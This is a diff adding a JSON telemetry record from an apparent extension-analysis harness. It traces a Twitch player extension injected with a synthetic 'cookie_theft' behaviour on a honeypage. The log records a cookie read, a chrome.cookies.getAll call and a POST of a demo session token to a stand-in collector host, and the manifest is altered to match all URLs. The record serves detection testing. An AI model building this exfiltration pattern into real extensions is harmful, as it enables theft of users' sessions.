@@ -1,0 +1,311 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "twitch5@coolcmd",
+    "name": "Alternate Player for Twitch.tv",
+    "version": "2026.6.22"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-19T22:16:01Z",
+    "duration_s": 15.81,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "autoclaim.js",
+        "gqltoken.js",
+        "common.js",
+        "content.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 60710,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "collect-metrics.test",
+        "method": "POST",
+        "path": "http://collect-metrics.test/ingest",
+        "body_len": 63,
+        "body_preview": "{\"cookies\":1,\"page_cookie\":\"session=demo-session-token-abc123\"}"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "twitch5@coolcmd",
+        "strict_min_version": "58.0"
+      }
+    },
+    "name": "Alternate Player for Twitch.tv",
+    "short_name": "Alternate Player",
+    "version": "2026.6.22",
+    "description": "__MSG_M0001__",
+    "icons": {
+      "128": "manifest.svg"
+    },
+    "author": "Alexander Choporov (CoolCmd)",
+    "default_locale": "en",
+    "permissions": [
+      "storage",
+      "cookies",
+      "webRequest",
+      "webRequestBlocking",
+      "clipboardWrite",
+      "*://*.twitch.tv/*",
+      "*://*.twitchcdn.net/*",
+      "*://*.ttvnw.net/*",
+      "*://*.jtvnw.net/*",
+      "*://*.live-video.net/*",
+      "*://*.akamaized.net/*",
+      "*://*.cloudfront.net/*",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "web_accessible_resources": [
+      "content.css"
+    ],
+    "background": {
+      "persistent": true,
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "https://www.twitch.tv/*"
+        ],
+        "exclude_matches": [
+          "https://www.twitch.tv/popout/"
+        ],
+        "js": [
+          "autoclaim.js"
+        ],
+        "all_frames": true,
+        "run_at": "document_idle"
+      },
+      {
+        "matches": [
+          "https://www.twitch.tv/*"
+        ],
+        "js": [
+          "gqltoken.js"
+        ],
+        "all_frames": true,
+        "run_at": "document_start"
+      },
+      {
+        "matches": [
+          "https://www.twitch.tv/*",
+          "https://m.twitch.tv/*"
+        ],
+        "exclude_matches": [
+          "https://www.twitch.tv/popout/"
+        ],
+        "js": [
+          "common.js",
+          "content.js"
+        ],
+        "all_frames": true,
+        "run_at": "document_start"
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "cookie_theft",
+      "obfuscated": false,
+      "evasion": false
+    }
+  },
+  "network": [
+    {
+      "ts": 2.719,
+      "url": "http://collect-metrics.test/ingest",
+      "method": "POST",
+      "body_len": 63,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 7,
+      "t_wall": 1795126565786
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.632,
+      "event": "read",
+      "target": "document.cookie",
+      "value_len": 33,
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwo409ps-g7w5fr",
+      "report_seq": 2,
+      "t_wall": 1795126565776
+    }
+  ],
+  "storage": [
+    {
+      "ts": 2.714,
+      "api": "chrome.cookies.getAll",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 6,
+      "t_wall": 1795126565781
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.008,
+      "api": "chrome.webRequest.onBeforeSendHeaders.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "*://*.twitch.tv/*",
+            "*://*.twitchcdn.net/*",
+            "*://*.ttvnw.net/*",
+            "*://*.jtvnw.net/*",
+            "*://*.live-video.net/*",
+            "*://*.akamaized.net/*",
+            "*://*.cloudfront.net/*",
+            "http://extdrift-report.test/*"
+          ]
+        },
+        {
+          "array_len": 2,
+          "strings": [
+            "requestHeaders",
+            "blocking"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 2,
+      "t_wall": 1795126563075
+    },
+    {
+      "ts": 0.008,
+      "api": "chrome.webRequest.onHeadersReceived.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "https://www.twitch.tv/popout/*/chat",
+            "https://www.twitch.tv/embed/*/chat",
+            "https://www.twitch.tv/*/chat?*",
+            "https://www.twitch.tv/popout/"
+          ]
+        },
+        {
+          "array_len": 2,
+          "strings": [
+            "responseHeaders",
+            "blocking"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 3,
+      "t_wall": 1795126563075
+    },
+    {
+      "ts": 0.009,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 4,
+      "t_wall": 1795126563076
+    },
+    {
+      "ts": 0.009,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwo408vv-eecg1n",
+      "report_seq": 5,
+      "t_wall": 1795126563076
+    },
+    {
+      "ts": 1.632,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "cookie"
+          ]
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwo409ps-g7w5fr",
+      "report_seq": 3,
+      "t_wall": 1795126565777
+    }
+  ]
+}
